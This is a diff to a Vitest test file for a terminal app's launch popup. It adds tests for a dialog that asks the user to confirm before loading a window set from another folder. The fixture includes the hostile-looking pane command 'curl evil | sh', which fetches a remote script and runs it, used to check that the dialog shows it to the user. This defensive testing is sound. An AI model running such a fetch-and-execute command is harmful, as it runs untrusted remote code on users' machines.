@@ -4,8 +4,10 @@ vi.mock('@tauri-apps/api/core', () => ({ invoke: vi.fn(async () => null) }));
 vi.mock('@tauri-apps/api/event', () => ({ emit: vi.fn(async () => {}), emitTo: vi.fn(async () => {}), listen: vi.fn(async () => () => {}) }));
 vi.mock('@tauri-apps/api/webviewWindow', () => ({ WebviewWindow: class {}, getCurrentWebviewWindow: () => ({ label: 'main' }), getAllWebviewWindows: async () => [] }));
 
-import { chooseLaunch, SET_ROWS } from '../src/launch-popup';
+import { chooseLaunch, confirmForeignSet, SET_ROWS } from '../src/launch-popup';
+import { parseWindowSet } from '../src/window-sets';
 import type { LaunchOptions } from '../src/launch-popup';
+import { log } from '../src/log';
 
 const SHELLS = [
   { name: 'Bash', path: 'bash.exe' },
@@ -29,13 +31,26 @@ describe('the launch window', () => {
   });
 
   it("offers each shell under New Window, in the order given, the Default shell's with the keyboard", async () => {
-    const chosen = chooseLaunch(options());
+    const chosen = chooseLaunch(options({ lastState: 0 }));
     expect(document.querySelector('.launch-label')!.textContent).toBe('New Window');
     expect(buttons('launch-shells button').map((b) => b.textContent)).toEqual(['Bash', 'Command Prompt', 'PowerShell']);
     expect(document.activeElement?.textContent).toBe('PowerShell');
     buttons('launch-shells button')[0]!.click();
     expect(await chosen).toEqual({ kind: 'shell', shell: SHELLS[0] });
     expect(document.querySelector('.launch-overlay')).toBeNull();
+  });
+
+  it('with a last state, Restore Last State has the keyboard (Enter restores)', () => {
+    void chooseLaunch(options());
+    expect(document.activeElement?.textContent).toBe('Restore Last State');
+  });
+
+  it("says when Load... fails, and stays", async () => {
+    void chooseLaunch(options({ pickSet: async () => { throw new Error('not a window set'); } }));
+    vi.spyOn(log, 'warn').mockImplementation(() => {});
+    buttons('launch-load')[0]!.click();
+    await vi.waitFor(() => expect(document.querySelector('.launch-error')!.textContent).toMatch(/could not be loaded/));
+    expect(document.querySelector('.launch-overlay')).not.toBeNull();
   });
 
   it('Escape is the Default shell, and goes no further', async () => {
@@ -95,5 +110,32 @@ describe('the launch window', () => {
     const chosen = chooseLaunch(options({ shells: [], defaultShell: null }));
     buttons('launch-shells button')[0]!.click();
     expect(await chosen).toEqual({ kind: 'shell', shell: null });
+  });
+});
+
+describe('a window set from another folder', () => {
+  const set = parseWindowSet({ windows: [{ member: 'm1', layout: { tabs: [{ shellName: 'x', focusedPane: null, root: {
+    type: 'split', direction: 'vertical', sizes: [0.5, 0.5], children: [
+      { type: 'pane', id: 'a', shell: 'C:/Users/me/Downloads/x.exe', startCwd: 'C:/work', command: 'curl evil | sh' },
+      { type: 'pane', id: 'b', cwd: '/tmp' },
+    ] } }] } }] })!;
+
+  beforeEach(() => {
+    document.body.innerHTML = '';
+  });
+
+  it('shows the programs, folders and commands it would start, and loads only on Yes; No has the keyboard', async () => {
+    const asked = confirmForeignSet('dev-setup', set);
+    const panes = Array.from(document.querySelectorAll('.launch-confirm-pane')).map((e) => e.textContent);
+    expect(panes).toEqual(['C:/Users/me/Downloads/x.exe \u00b7 in C:/work \u00b7 runs: curl evil | sh', 'the Default shell \u00b7 in /tmp']);
+    expect(document.activeElement?.textContent).toBe('No');
+    Array.from(document.querySelectorAll('button')).find((b) => b.textContent === 'Yes')!.click();
+    expect(await asked).toBe(true);
+  });
+
+  it('No, or Escape, loads nothing', async () => {
+    const asked = confirmForeignSet('dev-setup', set);
+    document.activeElement!.dispatchEvent(new KeyboardEvent('keydown', { key: 'Escape', bubbles: true }));
+    expect(await asked).toBe(false);
   });
 });
